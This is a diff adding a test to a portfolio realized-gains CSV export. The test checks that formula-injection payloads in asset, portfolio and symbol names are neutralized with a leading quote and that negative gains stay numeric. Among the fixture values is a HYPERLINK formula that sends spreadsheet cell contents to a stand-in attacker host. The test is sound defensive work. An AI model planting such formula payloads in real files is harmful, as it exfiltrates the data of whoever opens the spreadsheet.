@@ -269,6 +269,37 @@ test("the CSV holds exactly the sales on screen, in the same order", async () =>
   });
 });
 
+test("the realized gains CSV neutralizes formula payloads in portfolio and asset names while keeping negative gains numeric", async () => {
+  const injectedSales = [
+    sale({
+      financialAssetName: '=HYPERLINK("https://evil.tld?x="&A1,"Total")',
+      portfolioName: "=1+1",
+      realizedGain: -60,
+      symbol: "@SUM(1+1)",
+      transactionKey: 99,
+    }),
+  ];
+  mockReport(() => ({
+    ...response(null),
+    disposals: injectedSales,
+    totals: totals(injectedSales),
+  }));
+  const user = userEvent.setup();
+  renderWith(<PortfolioRealizedGains portfolioId={null} />);
+
+  const csv = await downloadCsv(user);
+
+  assert.equal(csv.length, 1);
+  assert.equal(csv[0]!["Portfolio"], "'=1+1");
+  assert.equal(csv[0]!["Asset"], "'@SUM(1+1)");
+  assert.equal(
+    csv[0]!["Name"],
+    '\'=HYPERLINK("https://evil.tld?x="&A1,"Total")',
+  );
+  assert.equal(csv[0]!["Realized gain"], "-60.00");
+  assert.equal(Number(csv[0]!["Realized gain"]), -60);
+});
+
 test("renders nothing before the first sale", () => {
   mockReport(() => ({
     ...response(null),
